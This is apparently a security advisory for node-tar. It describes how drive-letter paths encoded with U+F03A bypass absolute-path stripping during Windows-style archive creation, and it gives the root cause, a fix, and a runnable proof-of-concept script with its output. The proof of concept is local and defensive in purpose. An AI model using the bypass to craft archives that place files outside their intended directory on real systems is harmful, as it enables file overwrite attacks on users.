@@ -1,0 +1,147 @@
+node-tar: Windows Drive Root Bypasses preservePaths False in PackBase.#finish() via Post-Strip winchars.decode()
+
+### Summary
+
+When packing files or directories from disk with `platform: 'win32'` and default `preservePaths: false`, `PackBase.#finish()` in `src/pack.ts` calls `winchars.decode()` after `stripAbsolutePath()`. A source filename or directory starting with a drive letter followed by `U+F03A` (the `winchars` encoding of `:`) passes `stripAbsolutePath()` without stripping or warning and is then decoded into a drive-relative or absolute Windows drive path (`c:sample.txt`, `c:/`, or `c:/inside.txt`) in both async `create()` and sync `createSync()`.
+
+### Details
+
+- **Tested version & commit**: `v8.2.0` (`main` commit `b7e0c434597141493aa57eaba10361720e3fb355`, matching latest GitHub release and npm `tar@8.2.0`)
+- **Installation method**: Unmodified upstream `main` source executed directly with Node.js `v24.22.1` (`--experimental-transform-types` with a `.js`→`.ts` ESM resolve hook; no repository modifications)
+- **Deployment context**: Archive creation via `create()`, `createSync()`, `replace()`, `update()`, or `Pack` on Windows (or any caller specifying `platform: 'win32'`)
+- **Authentication mode & relevant config (secrets redacted)**: N/A (library API; no authentication)
+- **Default settings vs. opt-in features**: Affects default settings on Windows (`preservePaths: false`, `platform: 'win32'`); reproducible on POSIX by explicitly passing `platform: 'win32'`. Triggered when the drive-prefixed entry is passed as a top-level path (e.g., `c\uf03a`, `c\uf03a/inside.txt`, `c\uf03asample.txt`, or via `readdir()` entries); packing `'.'` prefixes `'./'` so `win32Root()` does not match.
+- **Affected files & symbols**:
+  - `src/pack.ts` — `PackBase.#finish()` (lines `472–494`; specifically lines `479–486`)
+  - `src/winchars.ts` — `decode()` (lines `15–16`)
+
+Vulnerable snippet (`src/pack.ts:479-493`):
+```ts
+    const [root, stripped] = opt.preservePaths
+      ? ['', entry.path]
+      : stripAbsolutePath(entry.path)
+    entry.path = stripped
+    if (fromPath) {
+      if (win32) entry.path = winchars.decode(entry.path)
+      if (entry.path === '') entry.path = './'
+    }
+    if (root) {
+      warn(opt, 'TAR_ENTRY_INFO', `stripping ${root} from absolute path`, {
+        entry,
+        path: root + entry.path,
+      })
+    }
+    if (fromPath && dir && !entry.path.endsWith('/')) entry.path += '/'
+```
+
+**Root cause**: `win32Root()` (`src/win32-path.ts:37-39`) checks `path.charCodeAt(1) === 58` (`':'`). Because `winchars.decode()` runs after `stripAbsolutePath()`, a drive letter followed by `U+F03A` (Unicode Private Use Area, valid on both Windows NTFS and POSIX—and the exact character `node-tar`'s own `winchars.encode()` emits for `:`) is not recognized as a drive root during `stripAbsolutePath()`. `stripAbsolutePath()` returns `['', 'c\uf03a...']` with no `TAR_ENTRY_INFO` warning, and `winchars.decode()` subsequently rewrites `U+F03A` to `:` so the emitted tar header contains `c:sample.txt`, `c:/`, or `c:/inside.txt`. Because `winchars` encodes `|`, `<`, `>`, `?`, and `:`, only drive-letter roots are affected (leading slashes and UNC/device prefixes are still stripped). Existing tests in `test/pack.test.ts` (`1256` for `<|>?.txt` and `1289` for `c:\\a\\b.txt`) do not cover this ordering.
+
+**Suggested fix**: Call `if (fromPath && win32) entry.path = winchars.decode(entry.path)` before `stripAbsolutePath(entry.path)` so decoded drive roots are stripped and emit `TAR_ENTRY_INFO` consistently with `preservePaths: false`. A minimal diff is saved at `scan-verify/node-tar/poc/01-pack-winchars-decode-after-strip-absolute-path.patch` (passes `git apply --check` and verified against the reproducer below; the full `ubq` test suite was not run because devDependencies are not installed).
+
+### Proof of concept
+
+**Setup**:
+```bash
+# Requires Node.js >= 22 (tested on v24.22.1) and a checkout of isaacs/node-tar at v8.2.0.
+export NODE_TAR_REPO=/path/to/node-tar
+```
+
+**Reproduction / Exploit**:
+```sh
+#!/usr/bin/env sh
+set -eu
+
+REPO_DIR="${NODE_TAR_REPO:-$(pwd)/scan-verify/node-tar/repo}"
+NODE_BIN="${NODE_BIN:-node}"
+
+"$NODE_BIN" --experimental-transform-types --input-type=module - "$REPO_DIR" <<'EOF'
+import { registerHooks } from 'node:module'
+import { existsSync, mkdirSync, mkdtempSync, rmSync, writeFileSync } from 'node:fs'
+import { join } from 'node:path'
+import { tmpdir } from 'node:os'
+import { pathToFileURL } from 'node:url'
+
+const repoDir = process.argv[2]
+registerHooks({
+  resolve(specifier, context, nextResolve) {
+    if (
+      specifier.endsWith('.js') &&
+      (specifier.startsWith('./') || specifier.startsWith('../')) &&
+      context.parentURL?.includes('/src/')
+    ) {
+      const tsUrl = new URL(specifier.replace(/\.js$/, '.ts'), context.parentURL)
+      if (existsSync(tsUrl)) return nextResolve(tsUrl.href, context)
+    }
+    return nextResolve(specifier, context)
+  },
+})
+
+const tar = await import(pathToFileURL(join(repoDir, 'src/server/index.ts')).href)
+
+const concat = arrs => {
+  const out = new Uint8Array(arrs.reduce((s, a) => s + a.length, 0))
+  let off = 0
+  for (const a of arrs) {
+    out.set(a, off)
+    off += a.length
+  }
+  return out
+}
+
+const packAndRead = async (cwd, paths, sync = false) => {
+  const warnings = []
+  const chunks = []
+  const opt = {
+    cwd,
+    platform: 'win32',
+    preservePaths: false,
+    onwarn: (code, msg) => warnings.push(`${code}: ${msg}`),
+  }
+  if (sync) {
+    for (const ch of tar.createSync(opt, paths)) chunks.push(ch)
+  } else {
+    for await (const ch of tar.create(opt, paths)) chunks.push(ch)
+  }
+  const entries = []
+  for await (const e of tar.entries(concat(chunks))) entries.push(e.path)
+  return { entries, warnings }
+}
+
+const dir = mkdtempSync(join(tmpdir(), 'nodetar-winchars-reverify-'))
+try {
+  mkdirSync(join(dir, 'c\uf03a'), { recursive: true })
+  writeFileSync(join(dir, 'c:ctrl.txt'), 'ctrl')
+  writeFileSync(join(dir, 'c\uf03asample.txt'), 'rel')
+  writeFileSync(join(dir, 'c\uf03a', 'inside.txt'), 'abs')
+
+  const ctrl = await packAndRead(dir, ['c:ctrl.txt'])
+  const rel = await packAndRead(dir, ['c\uf03asample.txt'])
+  const absFile = await packAndRead(dir, ['c\uf03a/inside.txt'])
+  const absDir = await packAndRead(dir, ['c\uf03a'])
+  const absSync = await packAndRead(dir, ['c\uf03a/inside.txt'], true)
+
+  console.log(`[CONTROL] paths=${JSON.stringify(ctrl.entries)} warnings=${JSON.stringify(ctrl.warnings)}`)
+  console.log(`[BYPASS:file] paths=${JSON.stringify(rel.entries)} warnings=${JSON.stringify(rel.warnings)}`)
+  console.log(`[BYPASS:dir-file] paths=${JSON.stringify(absFile.entries)} warnings=${JSON.stringify(absFile.warnings)}`)
+  console.log(`[BYPASS:dir-recursive] paths=${JSON.stringify(absDir.entries)} warnings=${JSON.stringify(absDir.warnings)}`)
+  console.log(`[BYPASS:sync] paths=${JSON.stringify(absSync.entries)} warnings=${JSON.stringify(absSync.warnings)}`)
+} finally {
+  rmSync(dir, { recursive: true, force: true })
+}
+EOF
+```
+
+**Observed output**:
+```text
+(node:47386) ExperimentalWarning: Transform Types is an experimental feature and might change at any time
+(Use `node --trace-warnings ...` to show where the warning was created)
+[CONTROL] paths=["ctrl.txt"] warnings=["TAR_ENTRY_INFO: stripping c: from absolute path"]
+[BYPASS:file] paths=["c:sample.txt"] warnings=[]
+[BYPASS:dir-file] paths=["c:/inside.txt"] warnings=[]
+[BYPASS:dir-recursive] paths=["c:/","c:/inside.txt"] warnings=[]
+[BYPASS:sync] paths=["c:/inside.txt"] warnings=[]
+```
+
+### Impact
+
+Archives created on Windows with default `preservePaths: false` can emit unstripped drive-relative (`c:sample.txt`) or absolute Windows drive paths (`c:/`, `c:/inside.txt`) without any `TAR_ENTRY_INFO` warning when packing a top-level file or directory whose name starts with a drive letter followed by `U+F03A` (both async `create()` and sync `createSync()`). `node-tar`'s own `extract()` still strips drive roots when `preservePaths: false`, so downstream exploitation requires an extractor that honors drive-prefixed tar entry paths.
